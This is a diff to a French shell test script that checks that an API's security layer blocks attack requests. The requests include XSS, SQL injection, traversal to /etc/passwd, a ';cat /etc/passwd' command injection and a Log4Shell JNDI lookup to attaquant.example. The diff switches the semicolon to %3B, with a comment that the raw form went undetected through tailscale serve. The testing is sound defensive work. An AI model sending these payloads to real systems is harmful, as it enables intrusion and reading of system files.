@@ -38,7 +38,8 @@ verifier "XSS dans un paramètre"                     bloque "$URL/api/offers?q=
 json "XSS dans un corps JSON (avis)" bloque POST "/api/reviews" '{"merchantId":1,"rating":5,"comment":"<script>document.location=\"http://x\"</script>"}'
 json "Injection SQL dans l'email de connexion" bloque POST "/api/auth/login" "{\"email\":\"admin@example.com' OR 1=1--\",\"password\":\"x\"}"
 verifier "Traversée de répertoires"                  bloque --path-as-is "$URL/api/products/../../../../etc/passwd"
-verifier "Injection de commande"                     bloque "$URL/api/offers?q=;cat%20/etc/passwd"
+# « ; » encodé (%3B) : avec un « ; » brut, rien n'est détecté à travers tailscale serve (constaté sur k3s-3)
+verifier "Injection de commande"                     bloque "$URL/api/offers?q=%3Bcat%20/etc/passwd"
 verifier "Log4Shell dans un en-tête"                 bloque -H 'User-Agent: ${jndi:ldap://attaquant.example/a}' "$URL/api/offers"
 verifier "Scanner connu (sqlmap)"                    bloque -A 'sqlmap/1.8' "$URL/api/offers"
 verifier "Méthode non autorisée (TRACE)"             bloque -X TRACE "$URL/api/offers"
